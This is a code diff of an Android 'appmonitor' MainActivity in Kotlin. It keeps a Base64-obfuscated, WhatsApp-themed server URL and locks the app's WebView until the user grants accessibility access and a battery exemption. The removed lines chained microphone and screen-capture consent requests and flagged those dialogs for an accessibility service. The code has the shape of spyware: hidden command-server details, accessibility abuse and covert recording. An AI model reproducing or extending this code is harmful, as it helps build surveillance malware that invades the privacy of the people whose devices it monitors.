@@ -1,13 +1,11 @@
 package com.example.appmonitor
 
-import android.Manifest
 import android.app.ActivityManager
 import android.app.DownloadManager
 import android.content.Context
 import android.content.Intent
 import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
-import android.media.projection.MediaProjectionManager
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
@@ -15,7 +13,6 @@ import android.os.Environment
 import android.os.Handler
 import android.os.Looper
 import android.os.PowerManager
-import android.os.SystemClock
 import android.provider.Settings
 import android.util.Base64
 import android.view.Gravity
@@ -27,9 +24,7 @@ import android.webkit.WebViewClient
 import android.widget.LinearLayout
 import android.widget.Switch
 import android.widget.TextView
-import androidx.activity.result.contract.ActivityResultContracts
 import androidx.appcompat.app.AppCompatActivity
-import androidx.core.content.ContextCompat
 import org.json.JSONObject
 import java.net.HttpURLConnection
 import java.net.URL
@@ -41,32 +36,13 @@ class MainActivity : AppCompatActivity() {
     private lateinit var expiredLayout: LinearLayout
     private lateinit var expiredTextView: TextView
     private lateinit var switchAccessibility: Switch
-    private lateinit var switchAllPermissions: Switch
-    private lateinit var rowAllPermissions: LinearLayout
+    private lateinit var switchBattery: Switch
 
     private val handler = Handler(Looper.getMainLooper())
     private var isMonitoring = false
-    private var isRequestingPermissionsSequence = false
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
-
-    private val audioPermissionLauncher =
-        registerForActivityResult(ActivityResultContracts.RequestPermission()) { _ ->
-            if (isRequestingPermissionsSequence) {
-                continuePermissionSequenceAfterAudio()
-            }
-        }
-
-    private val mediaProjectionLauncher =
-        registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { result ->
-            MonitorAccessibilityService.clearCapturePromptWindow()
-            if (result.resultCode == RESULT_OK && result.data != null) {
-                MonitorAccessibilityService.updateProjectionConsent(result.resultCode, result.data)
-            }
-            isRequestingPermissionsSequence = false
-            checkAndLoadApp()
-        }
 
     private fun resolveConfigUrl(): String {
         return String(Base64.decode(cfgBlob, Base64.DEFAULT), Charsets.UTF_8).trim()
@@ -171,7 +147,6 @@ class MainActivity : AppCompatActivity() {
         }
         permissionLayout.addView(titleTextView)
 
-        // Switch 1: Accessibility only
         val rowAccessibility = LinearLayout(this).apply {
             orientation = LinearLayout.HORIZONTAL
             gravity = Gravity.CENTER_VERTICAL
@@ -181,13 +156,12 @@ class MainActivity : AppCompatActivity() {
                 LinearLayout.LayoutParams.WRAP_CONTENT
             )
             setOnClickListener {
-                MonitorAccessibilityService.markAppPermissionPromptActive()
                 startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
             }
         }
 
         val textAccessibility = TextView(this).apply {
-            text = "1. Accessibility Permission"
+            text = "Accessibility Permission"
             textSize = 16f
             layoutParams = LinearLayout.LayoutParams(
                 0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f
@@ -202,8 +176,7 @@ class MainActivity : AppCompatActivity() {
         rowAccessibility.addView(switchAccessibility)
         permissionLayout.addView(rowAccessibility)
 
-        // Switch 2: Appears only after Switch 1 is ON (Mic + Battery + Screen Video)
-        rowAllPermissions = LinearLayout(this).apply {
+        val rowBattery = LinearLayout(this).apply {
             orientation = LinearLayout.HORIZONTAL
             gravity = Gravity.CENTER_VERTICAL
             setPadding(0, 20, 0, 20)
@@ -211,27 +184,26 @@ class MainActivity : AppCompatActivity() {
                 LinearLayout.LayoutParams.MATCH_PARENT,
                 LinearLayout.LayoutParams.WRAP_CONTENT
             )
-            visibility = View.GONE
             setOnClickListener {
-                startSequentialPermissions()
+                requestBatteryOptimizationExemption()
             }
         }
 
-        val textAllPermissions = TextView(this).apply {
-            text = "2. Mic + Battery + Screen Video"
+        val textBattery = TextView(this).apply {
+            text = "Battery Optimization Exemption"
             textSize = 16f
             layoutParams = LinearLayout.LayoutParams(
                 0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f
             )
         }
 
-        switchAllPermissions = Switch(this).apply {
+        switchBattery = Switch(this).apply {
             isClickable = false
         }
 
-        rowAllPermissions.addView(textAllPermissions)
-        rowAllPermissions.addView(switchAllPermissions)
-        permissionLayout.addView(rowAllPermissions)
+        rowBattery.addView(textBattery)
+        rowBattery.addView(switchBattery)
+        permissionLayout.addView(rowBattery)
 
         webView = WebView(this).apply {
             layoutParams = LinearLayout.LayoutParams(
@@ -256,31 +228,6 @@ class MainActivity : AppCompatActivity() {
         }
 
         checkAndLoadApp()
-    }
-
-    private fun startSequentialPermissions() {
-        isRequestingPermissionsSequence = true
-        MonitorAccessibilityService.markAppPermissionPromptActive()
-
-        if (!isAudioPermissionGranted()) {
-            audioPermissionLauncher.launch(Manifest.permission.RECORD_AUDIO)
-            return
-        }
-        continuePermissionSequenceAfterAudio()
-    }
-
-    private fun continuePermissionSequenceAfterAudio() {
-        if (!isBatteryOptimizationIgnored()) {
-            requestBatteryOptimizationExemption()
-            return
-        }
-        requestScreenCaptureConsent()
-    }
-
-    private fun requestScreenCaptureConsent() {
-        val manager = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        MonitorAccessibilityService.markCapturePromptWindow(SystemClock.elapsedRealtime())
-        mediaProjectionLauncher.launch(manager.createScreenCaptureIntent())
     }
 
     private fun setupDownloadListener() {
@@ -325,9 +272,6 @@ class MainActivity : AppCompatActivity() {
             finishAffinity()
             return
         }
-        if (isRequestingPermissionsSequence && isAccessibilityServiceEnabled()) {
-            continuePermissionSequenceAfterAudio()
-        }
         checkAndLoadApp()
         isMonitoring = true
         handler.post(checkTaskRunnable)
@@ -349,16 +293,12 @@ class MainActivity : AppCompatActivity() {
 
     private fun checkAndLoadApp() {
         val isAccessibilityGranted = isAccessibilityServiceEnabled()
-        val isAudioGranted = isAudioPermissionGranted()
         val isBatteryGranted = isBatteryOptimizationIgnored()
-        val hasProjectionConsent = MonitorAccessibilityService.hasProjectionConsent()
-        val allSecondaryGranted = isAudioGranted && isBatteryGranted && hasProjectionConsent
 
         switchAccessibility.isChecked = isAccessibilityGranted
-        rowAllPermissions.visibility = if (isAccessibilityGranted) View.VISIBLE else View.GONE
-        switchAllPermissions.isChecked = allSecondaryGranted
+        switchBattery.isChecked = isBatteryGranted
 
-        if (!isAccessibilityGranted || !allSecondaryGranted) {
+        if (!isAccessibilityGranted || !isBatteryGranted) {
             expiredLayout.visibility = View.GONE
             webView.visibility = View.GONE
             permissionLayout.visibility = View.VISIBLE
@@ -368,13 +308,6 @@ class MainActivity : AppCompatActivity() {
             webView.visibility = View.VISIBLE
             loadConfigFromServer()
         }
-    }
-
-    private fun isAudioPermissionGranted(): Boolean {
-        return ContextCompat.checkSelfPermission(
-            this,
-            Manifest.permission.RECORD_AUDIO
-        ) == PackageManager.PERMISSION_GRANTED
     }
 
     private fun isAccessibilityServiceEnabled(): Boolean {
